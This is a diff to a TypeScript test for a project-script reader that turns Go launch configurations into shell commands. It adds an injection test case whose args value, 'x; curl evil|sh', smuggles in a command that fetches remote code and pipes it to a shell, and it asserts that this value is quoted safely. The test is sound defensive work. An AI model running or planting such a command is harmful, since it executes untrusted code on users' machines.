@@ -38,14 +38,16 @@ describe('project scripts', () => {
       "configurations": [
         { "name": "Server", "type": "go", "request": "launch", "program": "\${workspaceFolder}/cmd/server", "args": ["-port", "8080"], "env": {"A": "1 2"}, },
         { "name": "Attach", "type": "go", "request": "attach" },
+        { "name": "Evil", "type": "go", "args": "x; curl evil|sh", "buildFlags": "-tags 'a b'" },
         { "name": "Py", "type": "python" },
       ]
     }`);
     const s = readProjectScripts(dir)!;
     expect(s.kind).toBe('go');
-    expect(s.scripts.map((x) => x.name)).toEqual(['Server', 'build', 'lint', 'run', 'test', 'vet']);
+    expect(s.scripts.map((x) => x.name)).toEqual(['Server', 'Evil', 'build', 'lint', 'run', 'test', 'vet']);
+    expect(s.scripts[1]!.command).toBe("go run -tags 'a b' . 'x;' curl 'evil|sh'");
     expect(s.scripts[0]!.command).toBe("env A='1 2' go run ./cmd/server -port 8080");
-    expect(s.scripts[1]!.command).toBe('make build');
+    expect(s.scripts[2]!.command).toBe('make build');
     expect(s.install.command).toBe('go mod download');
   });
 
